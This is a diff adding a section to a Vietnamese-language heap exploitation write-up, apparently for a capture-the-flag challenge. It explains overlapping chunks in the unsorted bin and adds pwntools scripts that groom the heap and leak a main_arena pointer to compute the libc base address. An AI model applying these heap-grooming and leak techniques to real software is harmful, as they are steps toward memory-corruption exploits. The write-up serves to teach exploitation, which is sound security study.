@@ -135,3 +135,36 @@ Sau khi free xong 8 chunk thì ta có:
 - 1 chunk 0x160 trong unsorted bins
 
 Trong các chunk 0x160 lại gồm cả `description` và `product` overlap lên nhau. Vì thế có nhiều chunk trùng với các chunk 0x50.
+
+Đồng thời thì ta có 1 chunk `0x160` nằm ở dưới unsorted bins. Bây giờ cần truy được lên chunk đó.
+
+Chunk trong unsorted bins đó bao gồm cả chunk `product[8]` vẫn chưa bị `free()`. Vì thế ta có thể leak `main_arena`.
+
+- Script:
+
+`malloc()` các chunk nằm trong bins ra để unsorted bị cắt ra chỉ còn 0x50:
+```py
+for i in range(8):
+    p.sendlineafter(b'choice:',b'1')
+    p.sendlineafter(b'Index:',str(i).encode())
+    p.sendafter(b'name:',str(i).encode()*0x20)
+    p.sendlineafter(b'price:',str(0x10101010).encode())
+    p.sendlineafter(b'score:',str(0x10101010).encode())
+    p.sendafter(b'description:',str(i).encode())
+    p.sendafter(b'manufacturer:',b'B'*0x18)
+```
+
+<img width="937" height="395" alt="image" src="https://github.com/user-attachments/assets/0fba1aa8-be8f-4a14-82a8-e75bd3f78b3c" />
+
+Các giờ đây thì chunk 0x110 đã bị tách ra chỉ còn chunk `products[8]` nằm trong unsoted bins để ta leak.
+
+- Script:
+```py
+p.sendlineafter(b'choice:',b'2')
+p.sendlineafter(b'Index:',str(8).encode())
+p.recvuntil(b'Name: ')
+libc_leak=u64(p.recv(6)+b'\x00\x00')
+libc.address=libc_leak-0x21ad20
+log.info('libc.address: '+hex(libc.address))
+```
+
